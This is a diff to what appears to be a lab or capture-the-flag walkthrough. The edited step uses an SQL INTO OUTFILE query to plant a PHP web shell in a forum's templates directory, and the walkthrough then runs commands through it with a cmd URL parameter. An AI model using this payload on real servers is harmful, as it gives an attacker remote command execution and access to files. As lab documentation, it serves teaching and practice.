@@ -516,12 +516,14 @@ Via the SQL Search of the DB we can inject a script that upon calling will open 
 ![image](https://user-images.githubusercontent.com/64751701/210547452-a8070639-d91c-4615-ba26-faccffdbd078.png)
 
 ```console
-SELECT "<HTML><BODY><FORM METHOD=\"GET\" NAME=\"myform\" ACTION=\"\"><INPUT TYPE=\"text\" NAME=\"cmd\"><INPUT TYPE=\"submit\" VALUE=\"Send\"><\FORM><pre><?php if($GET['cmd']){system($_GET[\'cmd\']);} ?> <\pre><\BODY><\HTML>" INTO OUTFILE '/var/www/forum/templates_c/wshell.php'
+SELECT "<pre><?php system($_GET[\'cmd\']) ?> <\pre>" INTO OUTFILE '/var/www/forum/templates_c/henneshell.php'
 ```
 
-We now can open the web shell with `https://192.168.56.101/forum/templates_c/wshell.php`
+We now can open the web shell with `https://192.168.56.101/forum/templates_c/henneshell.php`
 
 Here we can use shell commands by setting the `cmd` variable to the command we want to use. With this we can figure out who we are, where we are and even navigate through the file-system and see its contents. 
+
+`https://192.168.56.101/forum/templates_c/henneshell.php?cmd=pwd`
 
 In the `/home` directory we find a subdirectory called `LOOKATME`, which contains a file called `password`.
 
